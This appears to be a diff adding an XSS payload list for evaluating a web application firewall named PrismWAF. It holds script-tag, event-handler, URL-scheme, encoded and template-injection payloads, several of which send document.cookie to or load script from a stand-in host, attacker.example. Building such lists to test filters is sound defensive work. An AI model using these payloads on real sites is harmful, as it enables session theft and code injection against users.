@@ -1,0 +1,98 @@
+# Cross-site scripting. One payload per line; lines starting with "# " are
+# comments. Written for this evaluation from public cheat sheets (OWASP XSS
+# Filter Evasion, PortSwigger XSS cheat sheet), not from PrismWAF's
+# signatures.
+
+# Script tags
+<script>alert(1)</script>
+<script>alert(document.cookie)</script>
+<SCRIPT>alert('XSS')</SCRIPT>
+<script src=//attacker.example/x.js></script>
+<script>fetch('//attacker.example/?c='+document.cookie)</script>
+<script>new Image().src='//attacker.example/?'+document.cookie</script>
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<script/x>alert(1)</script>
+<script>eval(atob('YWxlcnQoMSk='))</script>
+<script>window['al'+'ert'](1)</script>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+</title><script>alert(1)</script>
+</textarea><script>alert(1)</script>
+<script>location='//attacker.example/'+document.cookie</script>
+
+# Event handlers
+<img src=x onerror=alert(1)>
+<img src=x onerror="alert(1)">
+<IMG SRC=x OnErRoR=alert(1)>
+<img/src=x/onerror=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<body onload=alert(1)>
+<input autofocus onfocus=alert(1)>
+<details open ontoggle=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<marquee onstart=alert(1)>
+<div onmouseover="alert(1)">hover</div>
+<select autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<iframe onload=alert(1)>
+<object onerror=alert(1)>
+<a onclick=alert(1)>click</a>
+" onmouseover="alert(1)
+' onfocus='alert(1)' autofocus='
+" autofocus onfocus=alert(1) x="
+<img src=x onerror=prompt(1)>
+<img src=x onerror=confirm(1)>
+<img src=x onerror=eval(String.fromCharCode(97,108,101,114,116,40,49,41))>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<img src=x onerror=top['al'+'ert'](1)>
+<img src=x onerror=alert`1`>
+
+# URLs and other vectors
+<a href="javascript:alert(1)">click</a>
+<a href=javascript:alert(1)>x</a>
+<a href="JaVaScRiPt:alert(1)">x</a>
+<a href="java&#x09;script:alert(1)">x</a>
+<a href="&#106;avascript:alert(1)">x</a>
+<iframe src="javascript:alert(1)">
+<iframe srcdoc="<script>alert(1)</script>">
+<object data="javascript:alert(1)">
+<embed src="javascript:alert(1)">
+<form action="javascript:alert(1)"><button>x</button></form>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>
+<iframe src="data:text/html,<script>alert(1)</script>">
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+<base href="javascript:alert(1)//">
+<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>
+<svg><script>alert(1)</script></svg>
+<svg><a xlink:href="javascript:alert(1)"><text x="20" y="20">x</text></a></svg>
+javascript:alert(document.domain)
+<link rel=import href=//attacker.example/x>
+<style>@import 'javascript:alert(1)';</style>
+<div style="background:url(javascript:alert(1))">
+
+# Encoded and obfuscated
+%3Cscript%3Ealert(1)%3C%2Fscript%3E
+%253Cscript%253Ealert(1)%253C%252Fscript%253E
+&lt;script&gt;alert(1)&lt;/script&gt;
+&#60;script&#62;alert(1)&#60;/script&#62;
+&#x3c;img src=x onerror=alert(1)&#x3e;
+\u003cscript\u003ealert(1)\u003c/script\u003e
+\x3cscript\x3ealert(1)\x3c/script\x3e
+＜script＞alert(1)＜/script＞
+<scr%00ipt>alert(1)</script>
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
+<svg/onload=&#x61;lert(1)>
+<img src="x" onerror="&#x61;&#x6c;&#x65;&#x72;&#x74;(1)">
+<IMG """><SCRIPT>alert("XSS")</SCRIPT>">
+
+# Template and DOM based
+{{constructor.constructor('alert(1)')()}}
+{{$on.constructor('alert(1)')()}}
+${alert(1)}
+';alert(1);//
+";alert(1);//
+</script><script>alert(1)</script>
+\";alert(1);//
+-alert(1)-
